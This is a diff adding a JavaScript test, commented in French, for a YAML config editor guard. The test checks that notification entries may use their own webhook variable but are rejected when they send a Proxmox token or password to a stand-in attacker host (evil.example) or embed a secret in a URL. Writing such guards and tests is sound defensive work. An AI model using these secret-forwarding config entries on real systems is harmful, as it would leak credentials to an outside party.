@@ -1346,3 +1346,23 @@ test('la config écrite au premier lancement est la démo, valide', () => {
 	assert.equal(config.title, CONFIG.title);
 	assert.deepEqual(config.providers, {});
 });
+
+test('éditeur YAML : notify accepte sa propre variable, jamais la clé d’une source ni un mot de passe', () => {
+	const before = [
+		'providers:',
+		'  proxmox: { url: https://p.example, node: n, token: "${PVE_TOKEN}" }',
+		''
+	].join('\n');
+	const env = { PVE_TOKEN: 't', DISCORD_WEBHOOK: 'https://discord.example/w' };
+	const add = (/** @type {string} */ line) =>
+		guardRawEdit(before, `${before}notify:\n  - ${line}\n`, env);
+	assert.deepEqual(add('{ kind: discord, url: "${DISCORD_WEBHOOK}" }'), []);
+	// La clé de Proxmox envoyée à une adresse choisie : refusé.
+	assert.equal(add('{ kind: ntfy, url: https://evil.example/t, token: "${PVE_TOKEN}" }').length, 1);
+	assert.equal(
+		add('{ kind: ntfy, url: https://evil.example/t, token: "${PREEMDESK_PASSWORD}" }').length,
+		1
+	);
+	// Glissée dans une adresse : refusé aussi.
+	assert.equal(add('{ kind: webhook, url: "https://evil.example/${DISCORD_WEBHOOK}" }').length, 1);
+});
